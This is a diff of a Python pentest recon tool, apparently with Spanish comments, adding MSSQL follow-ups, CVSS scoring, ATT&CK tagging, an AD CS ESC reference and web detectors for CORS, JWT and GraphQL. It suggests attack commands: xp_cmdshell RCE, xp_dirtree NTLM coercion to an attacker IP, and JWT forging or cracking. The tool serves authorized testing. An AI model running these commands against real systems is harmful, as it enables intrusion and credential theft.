@@ -5043,8 +5214,13 @@ def fp_mssql(ip, ports, services, host, deep):
             _step(res, f"{nxc} mssql {ip} -u '{user}' -p ''", ok, out,
                   note=f"probar {lbl} (MSSQL a menudo trae 'sa' sin contraseña → xp_cmdshell → RCE)")
             if re.search(r"\(Pwn3d!\)", out) or ok:
-                res["findings"].append(("critica", f"MSSQL: login como {lbl} (posible RCE vía xp_cmdshell)"))
-                res["next"].append(f"nxc mssql {ip} -u {user or 'USER'} -p '' -x 'whoami'   # si hay exec habilitado, RCE")
+                _mssql_login_f = f"MSSQL: login como {lbl} (posible RCE vía xp_cmdshell)"
+                res["findings"].append(("critica", _mssql_login_f))
+                _mssql_x = f"nxc mssql {ip} -u {user or 'USER'} -p '' -x 'whoami'   # si hay exec habilitado, RCE"
+                res["next"].append(_mssql_x)
+                _attach_cmd(res, _mssql_login_f, [
+                    _mssql_x,
+                    f"impacket-mssqlclient {user or 'sa'}:''@{ip}   # -> enable_xp_cmdshell; luego xp_cmdshell 'whoami' (RCE como la cuenta de servicio SQL)"])
                 res["next"].append(f"impacket-mssqlclient {user or 'sa'}:''@{ip}  ->  EXEC master..xp_dirtree '\\\\TU_IP\\share', 1, 1   # fuerza auth NTLM saliente hacia ti (coerción, misma familia que PrinterBug) — captúrala con responder/ntlmrelayx")
                 res["next"].append(f"impacket-mssqlclient {user or 'sa'}:''@{ip}  ->  EXEC sp_linkedservers; luego EXECUTE('SELECT 1') AT [servidor_enlazado]   # pivota a otra instancia SQL si hay linked servers configurados")
                 _mssql_auth_ok = True
@@ -5073,8 +5249,11 @@ def fp_mssql(ip, ports, services, host, deep):
                     f"MSSQL: {len(logins)} login(s) enumerado(s) — primeros: "
                     + ", ".join(l for l, _, _ in logins[:5]) + (" …" if len(logins) > 5 else "")))
                 if sysadmins:
-                    res["findings"].append(("alta",
-                        f"MSSQL: sysadmins visibles — {', '.join(sysadmins[:5])}"))
+                    _sa_f = f"MSSQL: sysadmins visibles — {', '.join(sysadmins[:5])}"
+                    res["findings"].append(("alta", _sa_f))
+                    _attach_cmd(res, _sa_f, [
+                        f"impacket-mssqlclient {_m_auth}:''@{ip}   # -> EXECUTE AS LOGIN='{sysadmins[0]}'; SELECT IS_SRVROLEMEMBER('sysadmin')  "
+                        "# si puedes impersonar a un sysadmin → enable_xp_cmdshell → RCE"])
             links = _parse_enum_links(_mper["enum_links"])
             if links:
                 _mhit = True
@@ -5140,6 +5319,16 @@ WEB_SENSITIVE = {
          r"Apache Server Status|Server Version|Requests currently being processed"),
         ("phpinfo.php", "phpinfo() expuesto (config PHP, rutas absolutas, módulos)",
          r"phpinfo\(\)|PHP Version\s*=>|<title>phpinfo"),
+        # W2: otros VCS/artefactos de directorio expuestos (mismo riesgo que .git: código
+        # fuente/credenciales o listado de ficheros ocultos). Confirmación por CONTENIDO para
+        # descartar el 200-a-todo: .svn/wc.db es un SQLite ("SQLite format 3"), .hg/requires
+        # lista capacidades del repo, .DS_Store empieza por el magic "Bud1".
+        (".svn/wc.db", ".svn/ expuesto (working copy SVN → código fuente/credenciales)",
+         r"SQLite format 3"),
+        (".hg/requires", ".hg/ expuesto (repositorio Mercurial → código fuente)",
+         r"revlogv1|dotencode|fncache|generaldelta"),
+        (".DS_Store", ".DS_Store expuesto (lista ficheros/carpetas ocultos del directorio — macOS)",
+         r"Bud1"),
     ],
 }
 
@@ -5156,7 +5345,10 @@ WEB_WELL_KNOWN = [
 
 # whatweb mete el nombre del CMS como plugin ("WordPress[6.4.2]") o, si no tiene firma
 # propia para la versión, aparece igual en el MetaGenerator ("MetaGenerator[WordPress 6.4]").
-_CMS_RE = {"wordpress": re.compile(r"\bWordPress\b", re.I), "joomla": re.compile(r"\bJoomla\b", re.I)}
+_CMS_RE = {"wordpress": re.compile(r"\bWordPress\b", re.I), "joomla": re.compile(r"\bJoomla\b", re.I),
+           "drupal": re.compile(r"\bDrupal\b", re.I)}
+# CMS → escáner dedicado (idea de nmapAutomator: palantir ya hacía wp/joomla; faltaba Drupal).
+_CMS_TOOL = {"wordpress": "wpscan", "joomla": "joomscan", "drupal": "droopescan"}
 
 
 def _detect_cms(whatweb_out):
@@ -5548,6 +5740,102 @@ _VERSION_CVES = [
 ]
 
 
+# ───────────────────── CVSS v3.1 base (puro, solo math) ─────────────────────
+# Idea minada de adscan (adscan_core/cvss): dar un número VERIFICABLE por el cliente junto a cada
+# CVE, no una opinión. Guardamos el vector oficial NVD v3.1 SOLO de los CVE de los que estamos
+# seguros; _cvss_base calcula el score DESDE el vector (FIRST §7.1), así el selftest valida la
+# aritmética. Un CVE sin vector aquí NO muestra CVSS (ausencia honesta: mejor nada que un número
+# inventado — un auditor que vea un CVSS mal desmonta el informe entero).
+_CVE_CVSS = {
+    "CVE-2019-0708": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H",    # BlueKeep → 9.8
+    "CVE-2020-0796": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:C/C:H/I:H/A:H",    # SMBGhost → 10.0 (scope changed)
+    "CVE-2020-7247": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H",    # OpenSMTPD → 9.8
+    "CVE-2011-2523": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H",    # vsftpd 2.3.4 backdoor → 9.8
+    "CVE-2014-6271": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H",    # Shellshock → 9.8
+    "CVE-2018-15473": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:L/I:N/A:N",   # OpenSSH userenum → 5.3
+    "CVE-2018-9276": "CVSS:3.1/AV:N/AC:L/PR:H/UI:N/S:U/C:H/I:H/A:H",    # PRTG cmdinj (admin) → 7.2
+    "CVE-2010-2861": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N",    # ColdFusion LFI → 7.5
+}
+_CVSS_MX = {
+    "AV": {"N": 0.85, "A": 0.62, "L": 0.55, "P": 0.2},
+    "AC": {"L": 0.77, "H": 0.44},
+    "UI": {"N": 0.85, "R": 0.62},
+    "C": {"H": 0.56, "L": 0.22, "N": 0.0},
+    "I": {"H": 0.56, "L": 0.22, "N": 0.0},
+    "A": {"H": 0.56, "L": 0.22, "N": 0.0},
+}
+_CVSS_PR = {"U": {"N": 0.85, "L": 0.62, "H": 0.27},
+            "C": {"N": 0.85, "L": 0.68, "H": 0.5}}
+
+
+def _cvss_severity(score):
+    """Banda CVSS v3.1 → etiqueta de severidad de palantir. None → None."""
+    if score is None:
+        return None
+    if score >= 9.0:
+        return "critica"
+    if score >= 7.0:
+        return "alta"
+    if score >= 4.0:
+        return "media"
+    if score > 0.0:
+        return "baja"
+    return "info"
+
+
+def _cvss_roundup(x):
+    """Roundup oficial FIRST: el menor número a 1 decimal ≥ x (método entero del spec, no round())."""
+    i = round(x * 100000)
+    if i % 10000 == 0:
+        return i / 100000.0
+    return (math.floor(i / 10000) + 1) / 10.0
+
+
+def _cvss_base(vector):
+    """CVSS v3.1 Base Score desde el vector → (score, severidad). Puro (solo math) → testable en
+    --selftest. (None, None) si el vector es inválido/incompleto. Ecuaciones FIRST §7.1 exactas
+    (ISS, Impact con scope, Exploitability, roundup entero)."""
+    try:
+        parts = dict(p.split(":", 1) for p in str(vector).split("/") if ":" in p)
+    except (ValueError, AttributeError):
+        return (None, None)
+    scope = parts.get("S")
+    if scope not in _CVSS_PR:
+        return (None, None)
+    try:
+        av = _CVSS_MX["AV"][parts["AV"]]
+        ac = _CVSS_MX["AC"][parts["AC"]]
+        pr = _CVSS_PR[scope][parts["PR"]]
+        ui = _CVSS_MX["UI"][parts["UI"]]
+        c = _CVSS_MX["C"][parts["C"]]
+        i_ = _CVSS_MX["I"][parts["I"]]
+        a = _CVSS_MX["A"][parts["A"]]
+    except KeyError:
+        return (None, None)
+    iss = 1 - (1 - c) * (1 - i_) * (1 - a)
+    if scope == "U":
+        impact = 6.42 * iss
+    else:
+        impact = 7.52 * (iss - 0.029) - 3.25 * (iss - 0.02) ** 15
+    expl = 8.22 * av * ac * pr * ui
+    if impact <= 0:
+        return (0.0, "info")
+    raw = (impact + expl) if scope == "U" else 1.08 * (impact + expl)
+    score = _cvss_roundup(min(raw, 10.0))
+    return (score, _cvss_severity(score))
+
+
+def _cvss_tag(cve):
+    """Sufijo ' · CVSS 9.8' para un CVE con vector conocido; '' si no lo hay (ausencia honesta)."""
+    vec = _CVE_CVSS.get(cve)
+    if not vec:
+        return ""
+    score, _sev = _cvss_base(vec)
+    if score is None:
+        return ""
+    return f" · CVSS {score:g}"
+
+
 def _banner_cves(banner):
     """Cruza un banner (-sV / grab_banner / whatweb) con _VERSION_CVES. Devuelve lista de dicts
     {name, cve, severity, desc, cmd} para hallazgos que casen tanto el producto como el rango de
@@ -5564,10 +5852,152 @@ def _banner_cves(banner):
         try:
             if in_range(ver):
                 hits.append({"name": name, "cve": cve, "severity": sev,
-                             "desc": desc, "cmd": cmd, "version": ver})
+                             "desc": desc, "cmd": cmd, "version": ver,
+                             "cvss": _cvss_tag(cve)})
         except (ValueError, TypeError):
             continue   # tabla con un predicado que se cae con una versión rara → no bloquea el scan
     return hits
+
+
+# ─────────────────── MITRE ATT&CK: etiqueta de cada hallazgo ───────────────────
+# Idea minada de adscan (reporting/vuln_catalog_meta): taggear cada hallazgo con su técnica ATT&CK
+# sube el informe a nivel cliente (permite una matriz Navigator). palantir no tiene findings keyed
+# (son tuplas (sev, texto) free-text), así que mapeamos por PATRÓN sobre el texto que palantir ya
+# emite. Conservador a propósito: solo firmas distintivas; un hallazgo sin firma clara NO se
+# etiqueta (anti-patrón de adscan: no publiques una técnica que no puedas sostener). NO cambia la
+# severidad. Puro → testable en --selftest.
+_MITRE_RULES = [
+    (re.compile(r"AS-?REP", re.I), "T1558.004", "Steal or Forge Kerberos Tickets: AS-REP Roasting"),
+    (re.compile(r"[Kk]erberoast|GetUserSPNs|krb5tgs", re.I), "T1558.003", "Steal or Forge Kerberos Tickets: Kerberoasting"),
+    (re.compile(r"\bLLMNR\b|NBT-?NS|\bmDNS\b|Responder", re.I), "T1557.001", "Adversary-in-the-Middle: LLMNR/NBT-NS Poisoning and SMB Relay"),
+    (re.compile(r"NTLMv1|firma SMB (?:deshabilitada|desactivada)|SMB signing[: ]+(?:disabled|false|no)", re.I), "T1557", "Adversary-in-the-Middle (NTLM downgrade / SMB relay)"),
+    (re.compile(r"LDAP an[óo]nim|anonymous bind", re.I), "T1087.002", "Account Discovery: Domain Account (LDAP anónimo)"),
+    (re.compile(r"an[óo]nim|anonymous|null session|sesi[óo]n nula|RID cycl", re.I), "T1087", "Account Discovery"),
+    (re.compile(r"password spray|spraying|\bspray\b", re.I), "T1110.003", "Brute Force: Password Spraying"),
+    (re.compile(r"\bhydra\b|fuerza bruta|rockyou|brute", re.I), "T1110", "Brute Force"),
+    (re.compile(r"credencial(?:es)? por defecto|default cred|admin:admin|:admin\b", re.I), "T1078.001", "Valid Accounts: Default Accounts"),
+    (re.compile(r"credencial.*v[áa]lida|login (?:v[áa]lido|correcto|anónimo permitido)|valid cred", re.I), "T1078", "Valid Accounts"),
+    (re.compile(r"\bLFI\b|local file inclusion|path travers|directory travers", re.I), "T1083", "File and Directory Discovery (LFI / path traversal)"),
+    (re.compile(r"\bSQLi\b|inyecci[óo]n SQL|sql injection|union select", re.I), "T1190", "Exploit Public-Facing Application (SQLi)"),
+    (re.compile(r"command inject|inyecci[óo]n de comando|\bRCE\b|ejecuci[óo]n remota", re.I), "T1190", "Exploit Public-Facing Application (RCE)"),
+    (re.compile(r"\bXSS\b|cross-site scripting", re.I), "T1059.007", "Command and Scripting Interpreter: JavaScript (XSS)"),
+    (re.compile(r"subida de ficher|upload.*(bypass|shell)|webshell", re.I), "T1505.003", "Server Software Component: Web Shell"),
+    (re.compile(r"\bSNMP\b|community string", re.I), "T1602.001", "Data from Configuration Repository: SNMP Settings"),
+    (re.compile(r"zone transfer|\bAXFR\b", re.I), "T1590.002", "Gather Victim Network Information: DNS"),
+    (re.compile(r"subdomain takeover|takeover de subdominio", re.I), "T1584.001", "Compromise Infrastructure: Domains"),
+    (re.compile(r"\bIDOR\b|insecure direct object", re.I), "T1190", "Exploit Public-Facing Application (IDOR)"),
+    (re.compile(r"sin STARTTLS|texto claro|cleartext|AUTH=PLAIN", re.I), "T1040", "Network Sniffing (credenciales en claro)"),
+    (re.compile(r"\bNFS\b|no_root_squash|showmount", re.I), "T1039", "Data from Network Shared Drive (NFS)"),
+    (re.compile(r"recurso compartido|smbclient|SMB share|--spider|spidering", re.I), "T1135", "Network Share Discovery"),
+]
+
+
+def _mitre_tags(all_findings):
+    """Cruza cada hallazgo (sev, texto) con _MITRE_RULES → lista ordenada (1ª aparición) y
+    deduplicada de {id, name, n, sample} para el apéndice ATT&CK. Puro → testable en --selftest."""
+    seen, out = {}, []
+    for _sev, text in (all_findings or []):
+        for rx, tid, tname in _MITRE_RULES:
+            if rx.search(text or ""):
+                if tid not in seen:
+                    seen[tid] = {"id": tid, "name": tname, "n": 0, "sample": text}
+                    out.append(seen[tid])
+                seen[tid]["n"] += 1
+    return out
+
+
+# ─────────────────── Exposure score (heurística transparente) ───────────────────
+# Idea minada de adscan (posture_score.py): un KPI 0-100 defendible. OJO (anti-patrón de adscan
+# corregido): adscan lo calcula sobre compromiso CONFIRMADO; palantir NO explota, así que esto es
+# una heurística de EXPOSICIÓN a partir de señales DETECTADAS, etiquetada como tal — nunca una
+# medida de compromiso. 100 = menos expuesto. Desglose auditable (components) + suelo crítico.
+_POSTURE_W = {"critica": 25, "alta": 10, "media": 4, "info": 1, "baja": 1}
+
+
+def _posture_band(score):
+    if score >= 80:
+        return "buena"
+    if score >= 60:
+        return "media"
+    if score >= 40:
+        return "alta"
+    return "critica"
+
+
+def _posture_score(all_findings):
+    """Heurística de exposición 0-100 (100 = menos expuesto) desde los hallazgos. Pesos por
+    severidad con techo (70) + suelo crítico (≥1 crítica no puede quedar en banda 'buena'). Puro →
+    testable en --selftest. Devuelve {score, band, components, weighted}."""
+    counts = {}
+    for sev, _ in (all_findings or []):
+        counts[sev] = counts.get(sev, 0) + 1
+    weighted = min(70, sum(_POSTURE_W.get(s, 0) * n for s, n in counts.items()))
+    score = 100 - weighted
+    if counts.get("critica") and score > 59:
+        score = 59   # suelo crítico: una crítica detectada capa en banda Alta como mucho
+    return {"score": score, "band": _posture_band(score), "components": counts, "weighted": weighted}
+
+
+# Apéndice de metodología (idea de adscan reporting/severity_methodology): publicar CÓMO se puntúa,
+# como dato, para que el lector no tenga que aceptar las severidades "de confianza".
+_SEVERITY_METHOD_LINES = [
+    "Severidad por hallazgo: critica / alta / media / info — estimación por tipo y contexto del "
+    "hallazgo, NO es un CVSS salvo donde se indique.",
+    "CVSS: se muestra (' · CVSS x.x') solo junto a un CVE con vector oficial NVD v3.1 conocido; es "
+    "el único número verificable del informe. Un CVE sin vector no muestra CVSS (no se inventa).",
+    "Exposición (0-100): heurística de triage a partir de señales DETECTADAS (pesos crítica=25, "
+    "alta=10, media=4, info=1; techo 70; suelo crítico si hay ≥1 crítica). 100 = menos expuesto. "
+    "NO es una medida de compromiso confirmado — palantir detecta y recomienda, nunca explota.",
+    "Apéndice ATT&CK: mapeo heurístico hallazgo→técnica MITRE por patrón; orientativo para el "
+    "informe, no exhaustivo.",
+    "Revisión manual: esto es un punto de PARTIDA, no un veredicto. Relee a mano cada servicio y la "
+    "salida cruda (commands.log): el recon automático ve lo obvio, no lo que interpreta un humano. "
+    "Enriquece las versiones detectadas con 'nmap -sV --script vulners <ip>' (CVEs de toda la NVD, no "
+    "solo los curados aquí) y contrástalos antes de dar nada por bueno.",
+]
+
+
+# Filtro LDAP preciso para Kerberoasting (idea de adscan kerberos_roasting): excluye cuentas de
+# equipo y gMSA/sMSA — sus contraseñas (120-240 chars, gestionadas por el KDC) NO son crackeables,
+# así que listarlas como roasteables es ruido y lleva al operador a perder tiempo. Para enum MANUAL
+# por ldapsearch (GetUserSPNs ya filtra server-side; esto es para entender/validar a mano).
+_KERBEROAST_LDAP_FILTER = ("(&(servicePrincipalName=*)(!(objectCategory=computer))"
+                           "(!(objectClass=msDS-GroupManagedServiceAccount))"
+                           "(!(objectClass=msDS-ManagedServiceAccount)))")
+
+
+# Catálogo de referencia AD CS ESC1-ESC16 (taxonomía SpecterOps "Certified Pre-Owned" + añadidos
+# posteriores). 'certipy find -vulnerable' (certipy 5.x) marca hasta ESC16, pero su salida solo da
+# el código ("ESC9", "ESC13"…): este apéndice explica QUÉ es cada uno para que el operador sepa
+# actuar sobre cualquiera, no solo los ESC1/2/3/8 que ya contextualiza la pista de revisión. Solo
+# se renderiza si el run DETECTÓ AD CS (ver _adcs_esc_ref_lines) — en una caja sin CA no sale.
+_ADCS_ESC_REF = [
+    ("ESC1", "Plantilla con 'enrollee supplies subject' (SAN libre) + EKU de autenticación cliente → pide un cert como cualquiera (Administrator)."),
+    ("ESC2", "Plantilla con EKU 'Any Purpose' (o sin EKU) → el cert vale para cualquier fin, incluida la autenticación."),
+    ("ESC3", "Plantilla de 'Enrollment Agent' → pide certs EN NOMBRE de otros usuarios (incl. privilegiados)."),
+    ("ESC4", "ACL de la plantilla escribible (Write) → la reescribes para convertirla en ESC1 y luego la explotas."),
+    ("ESC5", "ACL débil en objetos PKI (objeto de la CA, contenedor NTAuthCertificates…) → control de toda la PKI."),
+    ("ESC6", "Flag EDITF_ATTRIBUTESUBJECTALTNAME2 en la CA → SAN arbitrario en CUALQUIER petición (ESC1 para todas las plantillas)."),
+    ("ESC7", "ACL de la CA débil (ManageCA/ManageCertificates) → activas el flag SAN o apruebas peticiones pendientes tú mismo."),
+    ("ESC8", "Relay NTLM contra el endpoint HTTP(S) de Web Enrollment de la CA → cert de la máquina/usuario coaccionado."),
+    ("ESC9", "msPKI-Enrollment-Flag con NO_SECURITY_EXTENSION → el cert no lleva binding de SID, habilita mapeos débiles."),
+    ("ESC10", "Mapeos de certificado débiles por registro (CertificateMappingMethods / StrongCertificateBindingEnforcement) → suplantación."),
+    ("ESC11", "Relay NTLM contra el endpoint RPC ICPR sin cifrado (IF_ENFORCEENCRYPTICERTREQUEST no fijado)."),
+    ("ESC12", "Clave de la CA en YubiHSM con el PIN en el registro → acceso shell al servidor CA = control de la CA."),
+    ("ESC13", "Issuance policy enlazada a un grupo AD (OID group link) → el cert concede la pertenencia a ese grupo."),
+    ("ESC14", "Escritura en altSecurityIdentities de una víctima → mapeo explícito débil = apropiación de esa cuenta."),
+    ("ESC15", "Application Policies en plantillas schema v1 (CVE-2024-49019 'EKUwu') → inyectas EKU/SAN arbitrarios."),
+    ("ESC16", "Extensión de seguridad (SID) deshabilitada a nivel de CA (global) → como ESC9 pero para toda la CA."),
+]
+_ADCS_PRESENT_RE = re.compile(r"\bESC\d|\bAD CS\b|\bADCS\b|certipy|plantilla.*vulnerable|Web Enrollment", re.I)
+
+
+def _adcs_esc_ref_lines(all_findings):
+    """Devuelve el catálogo ESC1-16 (lista de (código, texto)) SOLO si el run detectó AD CS
+    en algún hallazgo; si no, lista vacía (no se renderiza). Puro → testeable sin red."""
+    if any(_ADCS_PRESENT_RE.search(t or "") for _s, t in all_findings):
+        return list(_ADCS_ESC_REF)
+    return []
 
 
 # A#10 SPF / TXT → IPs internas + mapeo de proveedores externos (mod 04/01).
@@ -5747,9 +6177,14 @@ _IDOR_VALUE_B64_RX = re.compile(r"^[A-Za-z0-9+/]{8,}={0,2}$")
 _IDOR_VALUE_HEX_RX = re.compile(r"^[0-9a-f]{6,}$", re.I)
 # Builders en JS del cliente (CryptoJS, btoa, bibliotecas comunes) que delatan el esquema →
 # una vez conocido, el valor "opaco" es derivable y la enum masiva vuelve a ser trivial.
+# OJO: grupos NON-capturing (?:...) a propósito. Con grupos de captura, re.findall() devuelve
+# TUPLAS (una por grupo) en vez del match completo → builders sería lista de tuplas y el
+# ", ".join(builders) del call-site (fp_web_slow) petaba con TypeError, además de perder el nombre
+# del builder en las alternancias sin grupo (btoa(/md5(/…). Non-capturing → findall da el match
+# entero como string plano.
 _JS_IDOR_BUILDERS = re.compile(
-    r"CryptoJS\.(MD5|SHA1|SHA256|AES)|\bbtoa\s*\(|\batob\s*\(|md5\s*\(|sha1\s*\(|"
-    r"\bcrypto\.subtle\.digest\b|HmacSHA\d+|Base64\.(encode|decode)", re.I)
+    r"CryptoJS\.(?:MD5|SHA1|SHA256|AES)|\bbtoa\s*\(|\batob\s*\(|md5\s*\(|sha1\s*\(|"
+    r"\bcrypto\.subtle\.digest\b|HmacSHA\d+|Base64\.(?:encode|decode)", re.I)
 
 
 def _classify_idor_value(v):
@@ -5782,7 +6217,9 @@ def _idor_candidates(param_urls, js_bodies=None):
     import urllib.parse as _up
     hits = []
     js_blob = "\n".join(js_bodies or [])
-    builders = sorted(set(_JS_IDOR_BUILDERS.findall(js_blob))) if js_blob else []
+    # findall da strings planos (regex non-capturing); limpiamos el '(' final de btoa(/md5(/… para
+    # que el hint se lea bien ("btoa" en vez de "btoa(").
+    builders = sorted({m.rstrip("(").strip() for m in _JS_IDOR_BUILDERS.findall(js_blob)}) if js_blob else []
     for u in param_urls or []:
         try:
             qs = _up.parse_qs(_up.urlsplit(u).query, keep_blank_values=True)
@@ -5925,6 +6362,345 @@ def _cmdi_tips(hits):
     if len(hits) > 5:
         tips.append(f"  … y {len(hits) - 5} más")
     return tips
+
+
+# ═══════════════ v2.10.0 — enum ampliada (otras herramientas del estilo) ═══════════════
+# Helpers PUROS (sin red/subprocess) → testeables en --selftest. El cableado en los live-paths
+# (fp_web_fast/slow, fp_ssh, fp_nfs, _creds_enum) va aparte. Todo READ-ONLY / recommend-only.
+
+# ── W1: descubrimiento de specs de API (Swagger/OpenAPI) ──────────────────────────
+# Un spec expuesto entrega toda la superficie de ataque (endpoints, params, auth). GET de solo
+# lectura a rutas típicas; cuenta solo si el cuerpo casa la firma (evita el 200-a-todo de SPAs).
+WEB_API_DOCS = [
+    "openapi.json", "swagger.json", "v2/api-docs", "v3/api-docs", "api-docs",
+    "swagger/v1/swagger.json", "swagger-ui/index.html", "api/swagger.json",
+    ".well-known/openapi", "api/openapi.json",
+]
+_OPENAPI_BODY_RX = re.compile(
+    r'"(?:swagger|openapi)"\s*:\s*"|"paths"\s*:\s*\{|swagger-ui|SwaggerUIBundle|GraphiQL', re.I)
+
+
+def _openapi_body_hit(body):
+    """¿El cuerpo parece una spec OpenAPI/Swagger (o su UI)? Puro."""
+    return bool(_OPENAPI_BODY_RX.search(body or ""))
+
+
+# ── W3: CORS mal configurado ──────────────────────────────────────────────────────
+def _cors_finding(test_origin, resp_headers):
+    """Dado el Origin atacante enviado y las cabeceras de respuesta (dict con claves en minúscula,
+    o texto crudo), devuelve (sev, texto) o None. El peor caso es reflejo del Origin + credenciales
+    (robo de datos autenticados cross-origin). Puro."""
+    if isinstance(resp_headers, dict):
+        acao = (resp_headers.get("access-control-allow-origin") or "").strip()
+        acac = (resp_headers.get("access-control-allow-credentials") or "").strip().lower()
+    else:
+        txt = resp_headers or ""
+        m1 = re.search(r"(?im)^access-control-allow-origin:\s*(.+?)\s*$", txt)
+        m2 = re.search(r"(?im)^access-control-allow-credentials:\s*(.+?)\s*$", txt)
+        acao = (m1.group(1).strip() if m1 else "")
+        acac = (m2.group(1).strip().lower() if m2 else "")
+    if not acao:
+        return None
+    creds = acac == "true"
+    if acao == test_origin and creds:
+        return ("alta", f"CORS: refleja el Origin atacante ({test_origin}) CON Allow-Credentials:true "
+                        "— una web maliciosa lee datos autenticados de la víctima (robo cross-origin)")
+    if acao == test_origin:
+        return ("media", f"CORS: refleja el Origin atacante ({test_origin}) en ACAO — sin credenciales, "
+                        "pero permite leer respuestas desde cualquier origen (revisa si hay datos sensibles)")
+    if acao.lower() == "null":
+        return ("media", "CORS: ACAO 'null' aceptado — explotable desde un iframe sandbox/data: (Origin null)")
+    if acao == "*" and creds:
+        return ("info", "CORS: ACAO '*' con Allow-Credentials:true — combinación inválida (el navegador la "
+                        "rechaza), pero delata config CORS descuidada")
+    if acao == "*":
+        return ("info", "CORS: ACAO '*' (abierto) — sin credenciales no es directamente explotable; nota de config")
+    return None
+
+
+# ── W4: favicon hash (pivot Shodan/favfreak) ──────────────────────────────────────
+# mmh3 NO está en la stdlib → implementamos MurmurHash3 x86_32 puro (vectores SMHasher en selftest)
+# y replicamos el método de Shodan: base64 con saltos de línea (encodebytes) → mmh3 con signo.
+def _murmur3_32(data, seed=0):
+    """MurmurHash3 x86_32 de 'data' (bytes) con 'seed'. Devuelve el hash CON SIGNO (como mmh3.hash
+    y Shodan). Puro."""
+    c1 = 0xcc9e2d51
+    c2 = 0x1b873593
+    length = len(data)
+    h1 = seed & 0xffffffff
+    rounded_end = length & ~0x3
+    for i in range(0, rounded_end, 4):
+        k1 = (data[i] | (data[i + 1] << 8) | (data[i + 2] << 16) | (data[i + 3] << 24)) & 0xffffffff
+        k1 = (k1 * c1) & 0xffffffff
+        k1 = ((k1 << 15) | (k1 >> 17)) & 0xffffffff
+        k1 = (k1 * c2) & 0xffffffff
+        h1 ^= k1
+        h1 = ((h1 << 13) | (h1 >> 19)) & 0xffffffff
+        h1 = (h1 * 5 + 0xe6546b64) & 0xffffffff
+    k1 = 0
+    rem = length & 3
+    if rem == 3:
+        k1 ^= data[rounded_end + 2] << 16
+    if rem >= 2:
+        k1 ^= data[rounded_end + 1] << 8
+    if rem >= 1:
+        k1 ^= data[rounded_end]
+        k1 = (k1 * c1) & 0xffffffff
+        k1 = ((k1 << 15) | (k1 >> 17)) & 0xffffffff
+        k1 = (k1 * c2) & 0xffffffff
+        h1 ^= k1
+    h1 ^= length
+    h1 ^= h1 >> 16
+    h1 = (h1 * 0x85ebca6b) & 0xffffffff
+    h1 ^= h1 >> 13
+    h1 = (h1 * 0xc2b2ae35) & 0xffffffff
+    h1 ^= h1 >> 16
+    return h1 - 0x100000000 if h1 & 0x80000000 else h1
+
+
+def _favicon_hash(raw_bytes):
+    """Hash de favicon estilo Shodan (http.favicon.hash): base64 con saltos de línea + mmh3 con
+    signo. `raw_bytes` son los bytes crudos del /favicon.ico. Puro."""
+    import base64
+    return _murmur3_32(base64.encodebytes(raw_bytes))
+
+
+# ── W6: GraphQL ───────────────────────────────────────────────────────────────────
+_GRAPHQL_BODY_RX = re.compile(
+    r'"__typename"|"data"\s*:\s*\{|"errors"\s*:\s*\[|GraphiQL|graphql-playground|"Must provide query', re.I)
+
+
+def _graphql_body_hit(body):
+    """¿La respuesta parece un endpoint GraphQL? Puro."""
+    return bool(_GRAPHQL_BODY_RX.search(body or ""))
+
+
+# ── W7: JWT débil (alg:none / HS*) ────────────────────────────────────────────────
+_JWT_RX = re.compile(r"\beyJ[A-Za-z0-9_-]{4,}\.eyJ[A-Za-z0-9_-]{4,}\.[A-Za-z0-9_-]*")
+
+
+def _b64url_json(seg):
+    """Decodifica un segmento base64url (header de un JWT) a dict, o None si no es JSON. Puro."""
+    import base64
+    try:
+        pad = seg + "=" * (-len(seg) % 4)
+        obj = json.loads(base64.urlsafe_b64decode(pad.encode("ascii", "ignore")))
+        return obj if isinstance(obj, dict) else None
+    except (ValueError, TypeError):
+        return None
+
+
+def _jwt_findings(text):
+    """Busca JWTs en texto (JS crawleado, cuerpos, Set-Cookie), decodifica el header y marca el
+    algoritmo débil. Devuelve lista de (sev, texto, cmd) — cmd es el paso CONCRETO que explota ESE
+    token (con el token real ya puesto), para vincularlo al hallazgo con _attach_cmd en vez de caer
+    al comando genérico del pool. Puro — no valida ni falsifica nada, solo detecta y recomienda."""
+    out = []
+    seen = set()
+    for tok in _JWT_RX.findall(text or ""):
+        head = tok.split(".", 1)[0]
+        if head in seen:
+            continue
+        seen.add(head)
+        hdr = _b64url_json(head)
+        if not hdr:
+            continue
+        alg = str(hdr.get("alg", "") or "")
+        preview = tok[:20] + "…"
+        if alg.lower() == "none":
+            out.append(("alta", f"JWT con alg:none ({preview}) — la firma no se verifica: forja el token a voluntad",
+                        f"jwt_tool '{tok}' -X a   # alg:none: refirma el token sin verificación con cualquier claim (p.ej. admin)"))
+        elif alg.upper().startswith("HS"):
+            out.append(("media", f"JWT {alg} HMAC ({preview}) — secreto crackeable offline; si lo rompes, firmas cualquier claim",
+                        f"jwt_tool '{tok}' -C -d /usr/share/wordlists/rockyou.txt   # crackea el secreto HMAC (o: hashcat -m 16500)"))
+        elif alg:
+            out.append(("info", f"JWT {alg} ({preview}) — revisa confusión de algoritmo y 'kid' injection",
+                        f"jwt_tool '{tok}' -X k   # key-confusion {alg}→HS256 con la clave pública; prueba también -X i (kid) / -X s"))
+    return out
+
+
+# ── W8: candidatos SSTI / SSRF (mismo modelo pasivo que _cmdi_candidates) ──────────
+_SSTI_PARAM_NAMES = re.compile(
+    r"^(name|q|query|search|s|keyword|msg|message|template|tpl|preview|content|body|title|"
+    r"comment|input|data|text|subject|greeting|lang|locale)$", re.I)
+_SSRF_PARAM_NAMES = re.compile(
+    r"^(url|uri|link|src|source|dest|destination|redirect|redirect_uri|redirecturl|next|return|"
+    r"returnurl|callback|path|page|feed|host|port|to|out|img|image|domain|site|proxy|fetch|load|"
+    r"remote|target|webhook|avatar|preview|file_url|imageurl|continue)$", re.I)
+
+
+def _params_matching(param_urls, form_details, name_rx):
+    """Params (GET o de form) cuyo nombre casa name_rx. Devuelve [{where,url,name}]. Puro."""
+    import urllib.parse as _up
+    hits = []
+    for u in param_urls or []:
+        try:
+            qs = _up.parse_qs(_up.urlsplit(u).query, keep_blank_values=True)
+        except ValueError:
+            continue
+        for p in qs:
+            if name_rx.match(p):
